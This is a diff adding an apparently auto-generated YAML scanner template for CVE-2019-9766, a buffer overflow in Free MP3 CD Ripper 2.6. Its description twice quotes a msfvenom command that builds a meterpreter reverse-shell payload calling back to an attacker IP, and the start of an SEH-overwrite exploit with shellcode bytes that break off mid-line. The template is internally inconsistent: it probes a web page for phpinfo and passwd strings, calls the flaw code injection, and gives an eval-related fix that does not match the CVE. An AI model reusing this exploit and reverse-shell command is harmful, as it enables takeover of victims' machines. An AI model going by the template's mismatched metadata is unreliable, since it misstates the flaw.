@@ -1,0 +1,115 @@
+Id:
+VulnIde: 'vuln-Tss-5508'
+Name: 'CVE-2019-9766-Free MP3 CD Ripper 缓冲区错误漏洞'
+CVEId: 'CVE-2019-9766'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/article/1464254.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      phpinfo()
+      uid=
+      root:x:0:0
+      eval(
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2019-9766-Free MP3 CD Ripper 缓冲区错误漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE-2019-9766%3C/h1%3E
+  %3Cp%3E利用 Free MP3 CD Ripper2.6 版本存在的缓冲区溢出漏洞，构造特殊的 MP3 文件，攻击者在使用播放器进行播放时，音频文件蜜饵利用缓冲区溢出漏洞执行任意代码。%3C/p%3E
+  %3Ch2%3E复现%3C/h2%3E
+  %3Cp%3E攻击机：kali201903 (192.168.198.142)%3C/p%3E
+  %3Cp%3E受害机：windows10 21H1 (192.168.198.137)%3C/p%3E
+  %3Cp%3E在受害机上安装好 Free MP3 CD Ripper 2.6，在 kali 机上利用 MSF 生成反向连接 shellcode：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Emsfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.198.142 lport=888 -f c --smallest
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240624/1719236646425282.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E将上述生成的 payload 替换下面这段代码中的 payload%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E# Stack-based buffer overflow in Free MP3 CD Ripper 2.6
+  buffer = "A" * 4116
+  NSEH = "\xeb\x06\x90\x90"
+  SEH = "\x84\x20\xe4\x66"
+  nops = "\x90" * 5
+  buf = ""
+  buf += "\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64\x8b\x50\x30"
+  buf += "\x8b\x52\x0c\x8b\x52\x14\x8b\x72\x28\x0f\xb7\x4a\x26\x31\xff"
+  buf += "\xac\x3c\x61\x7c\x02\x2c\x20\xc1\xcf\x0d\x01\xc7\xe2\xf2\x52"
+  buf += "\x57\x8b\x52\x10\x8b\x4a\x3c\x8b\x4c\x11\x78\xe3\x48\x01\xd1"
+  buf += "\x51\x8b\x59\x20\x01\xd3\x8b\x49\x18\xe3\x3a\x49\x8b\x34\x8b"
+  buf += "\x01\xd6\x31\xff\
+  
+  【判定依据】代码执行回显特征即判定。
+  【语料来源】xsssql（xsssql/aid-9469）
+Solution: |-
+  避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109469
+  https://github.com/zeronohacker/CVE-2019-9766
+  https://user-images.githubusercontent.com/65578786/190044303-edef1acf-b5e3-47dc-a0bf-f3713f4a2e45.png
+  https://user-images.githubusercontent.com/65578786/190044366-e7e2f51c-8e05-466b-ad1b-cc9ac7727e94.png
+  https://user-images.githubusercontent.com/65578786/190044401-94d4d22e-ede8-469c-bc4e-70f33aebb64d.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2019-9766-Free MP3 CD Ripper 缓冲区错误漏洞
+    Description: |
+      【语料描述】CVE-2019-9766-Free MP3 CD Ripper 缓冲区错误漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE-2019-9766%3C/h1%3E
+      %3Cp%3E利用 Free MP3 CD Ripper2.6 版本存在的缓冲区溢出漏洞，构造特殊的 MP3 文件，攻击者在使用播放器进行播放时，音频文件蜜饵利用缓冲区溢出漏洞执行任意代码。%3C/p%3E
+      %3Ch2%3E复现%3C/h2%3E
+      %3Cp%3E攻击机：kali201903 (192.168.198.142)%3C/p%3E
+      %3Cp%3E受害机：windows10 21H1 (192.168.198.137)%3C/p%3E
+      %3Cp%3E在受害机上安装好 Free MP3 CD Ripper 2.6，在 kali 机上利用 MSF 生成反向连接 shellcode：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Emsfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.198.142 lport=888 -f c --smallest
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240624/1719236646425282.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E将上述生成的 payload 替换下面这段代码中的 payload%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E# Stack-based buffer overflow in Free MP3 CD Ripper 2.6
+      buffer = "A" * 4116
+      NSEH = "\xeb\x06\x90\x90"
+      SEH = "\x84\x20\xe4\x66"
+      nops = "\x90" * 5
+      buf = ""
+      buf += "\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64\x8b\x50\x30"
+      buf += "\x8b\x52\x0c\x8b\x52\x14\x8b\x72\x28\x0f\xb7\x4a\x26\x31\xff"
+      buf += "\xac\x3c\x61\x7c\x02\x2c\x20\xc1\xcf\x0d\x01\xc7\xe2\xf2\x52"
+      buf += "\x57\x8b\x52\x10\x8b\x4a\x3c\x8b\x4c\x11\x78\xe3\x48\x01\xd1"
+      buf += "\x51\x8b\x59\x20\x01\xd3\x8b\x49\x18\xe3\x3a\x49\x8b\x34\x8b"
+      buf += "\x01\xd6\x31\xff\
+      
+      【判定依据】代码执行回显特征即判定。
+      【语料来源】xsssql（xsssql/aid-9469）
+    Solution: |
+      避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Code Injection (xsssql aid-9469)
+    Description: |
+      [Corpus] Code Injection in the component described by the article (aid-9469). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Avoid feeding untrusted input into eval/include/template engines; use allowlisted routing and upgrade affected frameworks.
+    AffectedProducts: ""
